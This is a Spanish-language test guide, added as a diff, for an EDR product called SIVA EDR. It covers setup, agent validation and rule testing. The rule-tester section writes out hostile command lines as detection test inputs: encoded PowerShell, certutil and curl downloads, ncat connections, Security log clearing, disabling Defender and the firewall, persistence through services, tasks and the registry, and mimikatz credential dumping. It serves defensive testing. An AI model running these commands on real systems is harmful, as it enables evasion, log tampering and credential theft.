@@ -1,0 +1,265 @@
+# -*- coding: utf-8 -*-
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣀⠤⠻⢿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡇
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⢊⣤⣄⣀⠀⠉⠛⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⢠⠁⣾⣿⠏⠀⠈⠲⣤⣄⣀⠈⠙⠛⠿⠿⣿⣿⣿⣿⠇⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠈⢸⣿⣿⠀⠀⠀⠛⠈⠻⣿⣿⣶⣦⣤⣀⡀⠀⠉⠉⢂⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠘⡈⠿⣿⡄⠀⠀⠀⠀⠀⢈⡟⠛⠛⠛⣛⡛⠛⠒⣦⡀⠃
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⣦⣌⡙⠲⢤⣀⣠⣴⣿⡇⠀⠀⠀⠈⠁⠀⢀⣿⡗⠸
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⣿⣿⣿⣶⣤⣉⠙⠻⠿⣿⣄⡀⠀⠀⠀⣠⣾⡿⢁⠃
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⢸⡟⠉⠿⢿⣿⣿⣿⣷⣶⣤⣌⣉⣙⠛⠛⠛⢋⠐⠁⠀
+# ⠀⠀⠀⠀⠀⠀⢀⣀⡀⡿⠄⠘⠠⢀⠌⠉⠛⠻⠿⢿⣿⣿⣿⣿⡟⠁⠀⠀⠀⠀
+# ⠀⣀⣤⣶⣾⣿⣿⣿⢻⣷⣀⠁⠀⡀⠀⠂⠤⢀⡀⡀⠀⠘⢹⡿⠀⠀⠀⠀⠀⠀
+# ⠙⢿⣿⣿⣿⣿⣿⣿⣧⡻⣿⣷⣤⣀⠁⠐⠀⠀⠰⠀⣀⣀⣼⠁⠀⠀⠀⠀⠀⠀
+# ⠀⠀⠉⠻⣿⣿⣿⣿⣿⣿⣮⣛⢿⣿⣿⣷⣦⣤⣤⣤⣤⣾⢣⣦⡀⠀⠀⠀⠀⠀
+# ⠀⠀⠀⠀⠀⠙⠻⣿⣿⣿⣿⣿⣿⣾⣭⣽⣟⣛⣛⣛⣻⣥⣿⣿⣿⣦⠀⠀⠀⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠉⠛⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣷⡀⠀⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠛⠛⠿⠿⠿⣿⣿⣿⣿⣿⣿⠿⠿⠓⠀⠀
+# SIVA EDR
+# Carlos Enrique Miguel Martinez 2027 - 2030
+SIVA EDR - COMANDOS DE PRUEBA
+Carlos Enrique Miguel Martinez
+Version Original SIVA
+
+IMPORTANTE
+Ejecute CMD o PowerShell como administrador.
+Reemplace C:\RUTA\SIVA.EDR por la ubicacion real del producto.
+Las simulaciones con SIVA-RuleTester NO ejecutan el comando indicado.
+No comparta agent-config.json ni data\ingest.token: contienen el token de ingesta.
+
+============================================================
+1. ENTRAR A LA CARPETA DEL EDR DESDE CMD
+============================================================
+
+cd /d "C:\RUTA\SIVA.EDR"
+
+============================================================
+2. COMPROBAR ARCHIVOS NECESARIOS
+============================================================
+
+dir bin\SIVA-Agent.exe
+dir bin\SIVA-Dashboard.exe
+dir bin\SIVA-RuleTester.exe
+dir config.json
+dir start_agent.bat
+dir start_dasboard.bat
+
+============================================================
+3. INICIAR EL DASHBOARD EN EL SERVIDOR
+============================================================
+
+start_dasboard.bat
+
+El servidor debe mostrar que escucha en 0.0.0.0:8888 y debe generar:
+agent-config.json
+data\ingest.token
+data\initial_administrator_password.txt
+
+============================================================
+4. CONFIRMAR IP Y PUERTO DEL SERVIDOR
+============================================================
+
+ipconfig
+netstat -ano | findstr :8888
+powershell -NoProfile -Command "Test-NetConnection -ComputerName 127.0.0.1 -Port 8888"
+powershell -NoProfile -Command "$c=Get-Content .\agent-config.json -Raw|ConvertFrom-Json; $c.server_url"
+netsh advfirewall firewall show rule name="SIVA EDR Dashboard 8888"
+
+Desde otro equipo sustituya IP_DEL_SERVIDOR:
+
+ping IP_DEL_SERVIDOR
+powershell -NoProfile -Command "Test-NetConnection -ComputerName IP_DEL_SERVIDOR -Port 8888"
+start http://IP_DEL_SERVIDOR:8888/
+
+============================================================
+5. PREPARAR E INICIAR UN AGENTE DISTRIBUIDO
+============================================================
+
+Copie agent-config.json generado por el servidor a la carpeta raiz del agente.
+Despues, en el endpoint:
+
+cd /d "C:\RUTA\SIVA.EDR"
+dir agent-config.json
+start_agent.bat
+
+Comprobaciones:
+
+tasklist | findstr /I "SIVA-Agent.exe"
+powershell -NoProfile -Command "$c=Get-Content .\config.json -Raw|ConvertFrom-Json; $c.server_url"
+powershell -NoProfile -Command "$c=Get-Content .\config.json -Raw|ConvertFrom-Json; $u=$c.server_url.TrimEnd('/')+'/api/agent/policy?hostname='+$env:COMPUTERNAME; Invoke-RestMethod -Uri $u -Headers @{'X-EDR-Ingest-Token'=$c.ingest_token} -TimeoutSec 8 | Select-Object version"
+
+El equipo debe aparecer en la pestana Equipos despues del primer heartbeat.
+
+============================================================
+6. EJECUTAR TODAS LAS VALIDACIONES AUTOMATICAS
+============================================================
+
+.venv38\Scripts\python.exe run_validations.py
+
+Resultado esperado:
+Ran 77 tests
+OK
+
+Si se trabaja solo con los binarios, use las simulaciones de las secciones siguientes.
+
+============================================================
+7. EJECUTAR TEST-SIVA-RULE DESDE POWERSHELL
+============================================================
+
+powershell -NoProfile -ExecutionPolicy Bypass -File ".\Test-SIVA-Rule.ps1" -ProcessName "powershell.exe" -CommandLine "powershell -EncodedCommand ZQB4AGE="
+
+Registrar el resultado en la base local:
+
+powershell -NoProfile -ExecutionPolicy Bypass -File ".\Test-SIVA-Rule.ps1" -ProcessName "powershell.exe" -CommandLine "powershell -EncodedCommand ZQB4AGE=" -Record
+
+Con ruta, usuario e IP remota:
+
+powershell -NoProfile -ExecutionPolicy Bypass -File ".\Test-SIVA-Rule.ps1" -ProcessName "nmap.exe" -CommandLine "nmap -sV 192.0.2.10" -Executable "C:\Program Files (x86)\Nmap\nmap.exe" -Username "LAB\analista" -RemoteAddress "192.0.2.10" -Record
+
+============================================================
+8. SIMULACIONES SEGURAS DE REGLAS PRINCIPALES DESDE CMD
+============================================================
+
+PowerShell codificado:
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -EncodedCommand ZQB4AGE=" --record
+
+PowerShell oculto:
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -WindowStyle Hidden" --record
+
+PowerShell con bypass:
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -ExecutionPolicy Bypass" --record
+
+Descarga con curl:
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl https://example.invalid/demo.exe" --record
+
+Transferencia con certutil:
+bin\SIVA-RuleTester.exe --process certutil.exe --command "certutil -urlcache -split -f https://example.invalid/demo.exe" --record
+
+Nmap ejecutado directamente:
+bin\SIVA-RuleTester.exe --process nmap.exe --command "nmap -sV 192.0.2.10" --executable "C:\Program Files (x86)\Nmap\nmap.exe" --record
+
+Nmap invocado desde CMD:
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c nmap -sV 192.0.2.10" --record
+
+Nmap invocado desde PowerShell:
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell nmap -sV 192.0.2.10" --record
+
+Instalacion simulada de Nmap:
+bin\SIVA-RuleTester.exe --process winget.exe --command "winget install --id Insecure.Nmap" --record
+
+Zenmap:
+bin\SIVA-RuleTester.exe --process pythonw.exe --executable "C:\Program Files (x86)\Nmap\zenmap\bin\pythonw.exe" --command "pythonw.exe -c from zenmapGUI.App import run;run()" --record
+
+Advanced IP Scanner:
+bin\SIVA-RuleTester.exe --process advanced_ip_scanner.exe --command "advanced_ip_scanner.exe" --executable "C:\Program Files (x86)\Advanced IP Scanner\advanced_ip_scanner.exe" --record
+
+Instalacion simulada de Advanced IP Scanner:
+bin\SIVA-RuleTester.exe --process winget.exe --command "winget install --id Famatech.AdvancedIPScanner" --record
+
+Ncat:
+bin\SIVA-RuleTester.exe --process ncat.exe --command "ncat.exe 192.0.2.10 443" --record
+
+Descubrimiento SMB:
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Get-SmbShare" --record
+
+Enumeracion de red:
+bin\SIVA-RuleTester.exe --process netstat.exe --command "netstat -ano" --record
+
+TeamViewer:
+bin\SIVA-RuleTester.exe --process TeamViewer.exe --command "TeamViewer.exe" --executable "C:\Program Files (x86)\TeamViewer\TeamViewer.exe" --record
+
+AnyDesk:
+bin\SIVA-RuleTester.exe --process AnyDesk.exe --command "AnyDesk.exe" --executable "C:\Program Files (x86)\AnyDesk\AnyDesk.exe" --record
+
+RustDesk:
+bin\SIVA-RuleTester.exe --process rustdesk.exe --command "rustdesk.exe" --executable "C:\Program Files\RustDesk\rustdesk.exe" --record
+
+Herramienta remota desde carpeta temporal:
+bin\SIVA-RuleTester.exe --process AnyDesk.exe --command "%%TEMP%%\AnyDesk.exe" --executable "C:\Users\analista\AppData\Local\Temp\AnyDesk.exe" --record
+
+Limpieza simulada del Event Log:
+bin\SIVA-RuleTester.exe --process wevtutil.exe --command "wevtutil cl Security" --record
+
+Manipulacion simulada de Defender:
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Set-MpPreference -DisableRealtimeMonitoring true" --record
+
+Manipulacion simulada del firewall:
+bin\SIVA-RuleTester.exe --process netsh.exe --command "netsh advfirewall set allprofiles state off" --record
+
+Creacion simulada de servicio:
+bin\SIVA-RuleTester.exe --process sc.exe --command "sc create Demo binPath= demo.exe" --record
+
+Creacion simulada de tarea programada:
+bin\SIVA-RuleTester.exe --process schtasks.exe --command "schtasks /create /tn Demo /tr demo.exe" --record
+
+Persistencia simulada en registro:
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run" --record
+
+Volcado simulado de credenciales:
+bin\SIVA-RuleTester.exe --process mimikatz.exe --command "mimikatz sekurlsa::logonpasswords" --record
+
+============================================================
+9. PRUEBAS REALES Y NO DESTRUCTIVAS CON EL AGENTE ACTIVO
+============================================================
+
+Estas ordenes si son ejecutadas y deben utilizarse unicamente en el laboratorio autorizado.
+
+whoami /all
+netstat -ano
+powershell -NoProfile -Command "Get-NetTCPConnection | Select-Object -First 5"
+curl -I http://IP_DEL_SERVIDOR:8888/
+
+Si Nmap esta instalado, limitar el escaneo al propio equipo:
+
+nmap -sT -Pn -p 8888 127.0.0.1
+
+Verifique en Alertas, Logs y Eventos de Seguridad y Alertas por equipo.
+
+============================================================
+10. PROBAR EL ANALISIS DE ARCHIVOS
+============================================================
+
+Desde el Explorador de Windows:
+Clic derecho sobre un archivo y seleccione "Analizar con SIVA EDR".
+
+Desde CMD:
+
+bin\SIVA-File-Scanner.exe "C:\RUTA\ARCHIVO_DE_PRUEBA.txt"
+
+No utilice malware real. Para validar hash, agregue previamente el SHA-256 de un
+archivo inofensivo en Indicadores de malware y analice ese mismo archivo.
+
+Calcular SHA-256:
+
+certutil -hashfile "C:\RUTA\ARCHIVO_DE_PRUEBA.txt" SHA256
+
+============================================================
+11. VALIDAR ACTUALIZACION Y RESPUESTA DESDE EL DASHBOARD
+============================================================
+
+1. Abra Equipos.
+2. Confirme IP, sistema operativo, usuario y ultimo contacto.
+3. Seleccione el endpoint.
+4. Pulse Actualizar seleccionados.
+5. Confirme que la politica aparezca como Actualizada.
+6. Cree una regla en modo Solo alertar.
+7. Use Probar coincidencia.
+8. Guarde y distribuya la politica.
+9. Active Bloquear unicamente despues de validar falsos positivos.
+
+============================================================
+12. DETENER COMPLETAMENTE SIVA EDR
+============================================================
+
+close_edr.bat
+
+Comprobar que termino:
+
+tasklist | findstr /I "SIVA-Agent.exe SIVA-Dashboard.exe SIVA-Notifier.exe"
+netstat -ano | findstr :8888
+
+============================================================
+13. CATALOGO EXTENDIDO
+============================================================
+
+El archivo comandos-prueba.txt contiene una simulacion individual adicional para
+cada regla PROC disponible. Todos esos valores se procesan como texto y no se ejecutan.
